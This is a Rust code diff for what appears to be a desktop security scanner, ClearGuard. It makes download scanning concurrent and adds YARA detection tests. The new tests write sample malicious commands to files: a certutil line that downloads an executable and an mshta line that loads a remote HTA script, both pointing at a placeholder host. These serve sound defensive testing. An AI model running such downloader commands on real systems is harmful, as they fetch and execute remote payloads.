@@ -417,6 +417,8 @@ pub fn spawn_download_watcher(app: AppHandle) {
                 .into_iter()
                 .collect();
 
+        let in_flight: Arc<Mutex<HashSet<PathBuf>>> = Arc::new(Mutex::new(HashSet::new()));
+
         for res in rx {
             let Ok(event) = res else { continue };
             if !matches!(event.kind, EventKind::Create(_) | EventKind::Modify(_)) {
@@ -443,51 +445,67 @@ pub fn spawn_download_watcher(app: AppHandle) {
                     continue;
                 }
 
-                // Wait until file size & modified timestamp stabilize and file is unlocked
-                if !wait_until_file_stable(&path) {
-                    continue;
+                // Deduplicate concurrent events and inspect each file in its own non-blocking worker
+                {
+                    let Ok(mut guard) = in_flight.lock() else { continue };
+                    if guard.contains(&path) {
+                        continue;
+                    }
+                    guard.insert(path.clone());
                 }
 
-                let sig_map = app
-                    .try_state::<DbState>()
-                    .map(|db| load_signature_map(&db));
-                let yara_rules = compile_builtin_yara_rules();
+                let app_clone = app.clone();
+                let in_flight_clone = Arc::clone(&in_flight);
+                std::thread::spawn(move || {
+                    if wait_until_file_stable(&path) {
+                        let sig_map = app_clone
+                            .try_state::<DbState>()
+                            .map(|db| load_signature_map(&db));
+                        let yara_rules = compile_builtin_yara_rules();
 
-                if let Some((_hash, threat_name)) =
-                    evaluate_file(&path, sig_map.as_ref(), yara_rules.as_ref())
-                {
-                    if let Some(db_state) = app.try_state::<DbState>() {
-                        if let Ok(conn) = db_state.conn.lock() {
-                            let target_str = path.to_string_lossy().to_string();
-                            if let Ok(incident) = insert_incident(
-                                &conn,
-                                "malware_download",
-                                "high",
-                                None,
-                                None,
-                                None,
-                                Some(&target_str),
-                                "alerted",
-                                &format!("Suspicious downloaded file detected: {}", threat_name),
-                            ) {
-                                crate::shield::notify_windows_toast(
-                                    "ClearGuard: Suspicious Download",
-                                    &format!("{} ({})", threat_name, target_str),
-                                );
-                                let _ = app.emit("security:incident_detected", incident);
+                        if let Some((_hash, threat_name)) =
+                            evaluate_file(&path, sig_map.as_ref(), yara_rules.as_ref())
+                        {
+                            if let Some(db_state) = app_clone.try_state::<DbState>() {
+                                if let Ok(conn) = db_state.conn.lock() {
+                                    let target_str = path.to_string_lossy().to_string();
+                                    if let Ok(incident) = insert_incident(
+                                        &conn,
+                                        "malware_download",
+                                        "high",
+                                        None,
+                                        None,
+                                        None,
+                                        Some(&target_str),
+                                        "alerted",
+                                        &format!("Suspicious downloaded file detected: {}", threat_name),
+                                    ) {
+                                        crate::shield::notify_windows_toast(
+                                            "ClearGuard: Suspicious Download",
+                                            &format!("{} ({})", threat_name, target_str),
+                                        );
+                                        let _ = app_clone.emit("security:incident_detected", incident);
+                                    }
+                                }
                             }
                         }
                     }
-                }
+                    if let Ok(mut guard) = in_flight_clone.lock() {
+                        guard.remove(&path);
+                    }
+                });
             }
         }
     });
 }
 
-/// Waits up to ~2s for a newly written/renamed download to finish flushing and unlock.
+/// Waits up to 60s for a newly written/renamed download to finish flushing and unlock.
 fn wait_until_file_stable(path: &Path) -> bool {
     let mut prev: Option<(u64, std::time::SystemTime)> = None;
-    for _ in 0..10 {
+    for _ in 0..120 {
+        if !path.exists() {
+            return false;
+        }
         if let Ok(meta) = fs::metadata(path) {
             if meta.is_file() {
                 if let Ok(mtime) = meta.modified() {
@@ -499,7 +517,7 @@ fn wait_until_file_stable(path: &Path) -> bool {
                 }
             }
         }
-        std::thread::sleep(std::time::Duration::from_millis(180));
+        std::thread::sleep(std::time::Duration::from_millis(500));
     }
     false
 }
@@ -735,6 +753,18 @@ mod tests {
         let dropper_res = evaluate_file(&dropper_ps1, None, yara_rules.as_ref());
         assert!(dropper_res.is_some());
         assert_eq!(dropper_res.unwrap().1, "YARA.ClearGuard_PS_Remote_Dropper");
+
+        let certutil_bat = dir.join("dl.bat");
+        fs::write(&certutil_bat, b"certutil -urlcache -split -f http://example.invalid/a.exe").unwrap();
+        let certutil_res = evaluate_file(&certutil_bat, None, yara_rules.as_ref());
+        assert!(certutil_res.is_some());
+        assert_eq!(certutil_res.unwrap().1, "YARA.ClearGuard_Certutil_Downloader");
+
+        let mshta_hta = dir.join("evil.hta");
+        fs::write(&mshta_hta, b"mshta http://example.invalid/a.hta WScript.Shell").unwrap();
+        let mshta_res = evaluate_file(&mshta_hta, None, yara_rules.as_ref());
+        assert!(mshta_res.is_some());
+        assert_eq!(mshta_res.unwrap().1, "YARA.ClearGuard_Mshta_Remote_Loader");
 
         let _ = fs::remove_dir_all(&dir);
     }
